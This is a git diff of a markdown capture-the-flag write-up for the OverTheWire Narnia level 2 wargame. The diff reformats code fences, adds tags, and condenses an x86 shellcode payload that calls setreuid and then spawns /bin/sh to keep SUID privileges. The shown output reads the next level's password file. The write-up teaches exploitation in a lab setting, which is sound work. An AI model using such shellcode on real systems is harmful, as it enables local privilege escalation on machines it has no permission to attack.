@@ -7,7 +7,7 @@ category: "Pwn"
 series: "narnia"
 seriesOrder: 2
 difficulty: "Intermediate"
-tags: ["overthewire", "pwn", "shellcode", "suid"]
+tags: ["overthewire", "pwn", "shellcode", "suid", "xor", "ssh"]
 officialUrl: "https://overthewire.org/wargames/narnia/narnia2.html"
 comments: true
 readingTime: 2
@@ -95,28 +95,19 @@ int main(){
    * gets EUID → copies to both RUID & EUID via `setreuid` (so the shell **keeps** SUID),
    * executes `/bin/sh` without null bytes in the middle.
 
-   ```bash
-   unset EGG
-   export EGG=$(python3 - <<'PY'
-   ```
-
+```bash
+unset EGG
+export EGG=$(python3 - <<'PY'
 import sys
 sys.stdout.buffer.write(
-b"\x31\xc0\x31\xdb\x31\xc9\x31\xd2"      # xor eax,ebx,ecx,edx
-b"\xb0\x31\xcd\x80"                      # eax=49 (geteuid); int 0x80 -> eax=euid
-b"\x93"                                  # xchg eax,ebx   (ebx=euid)
-b"\x89\xd9"                              # mov ecx,ebx    (ecx=euid)
-b"\xb0\x46\xcd\x80"                      # eax=70 (setreuid); setreuid(euid,euid)
-b"\x31\xc0\x50"                          # push 0
-b"\x68\x2f\x2f\x73\x68"                  # push //sh
-b"\x68\x2f\x62\x69\x6e"                  # push /bin
-b"\x89\xe3\x50\x53\x89\xe1"              # ebx=esp; push 0; push ebx; ecx=esp
-b"\x99\xb0\x0b\xcd\x80"                  # execve("/bin/sh", argv, NULL)
+    b"\x31\xc0\x31\xdb\x31\xc9\x31\xd2"
+    b"\xb0\x31\xcd\x80\x93\x89\xd9\xb0\x46\xcd\x80"
+    b"\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e"
+    b"\x89\xe3\x50\x53\x89\xe1\x99\xb0\x0b\xcd\x80"
 )
 PY
 )
-
-````
+```
 
 *Why?* No `\x00` bytes inside; privilege sync happens before spawning the shell.
 
@@ -128,7 +119,7 @@ Trying to execute EGG!
 whoami
 # narnia2
 cat /etc/narnia_pass/narnia2
-````
+```
 
 ---
 
